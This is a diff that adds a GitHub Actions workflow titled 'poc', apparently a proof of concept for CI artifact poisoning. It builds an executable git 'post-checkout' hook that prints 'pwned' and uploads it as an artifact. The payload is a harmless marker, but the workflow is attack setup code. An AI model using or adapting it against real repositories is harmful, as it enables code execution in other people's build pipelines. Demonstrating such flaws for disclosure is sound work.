@@ -1,0 +1,19 @@
+name: poc
+
+on: push
+
+jobs:
+  build:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Create payload
+        run: |
+          mkdir payload
+          printf '#!/bin/sh\necho pwned >&2\n' > payload/post-checkout
+          chmod +x payload/post-checkout
+
+      - name: Upload artifact
+        uses: actions/upload-artifact@v4
+        with:
+          name: artifact
+          path: payload/post-checkout
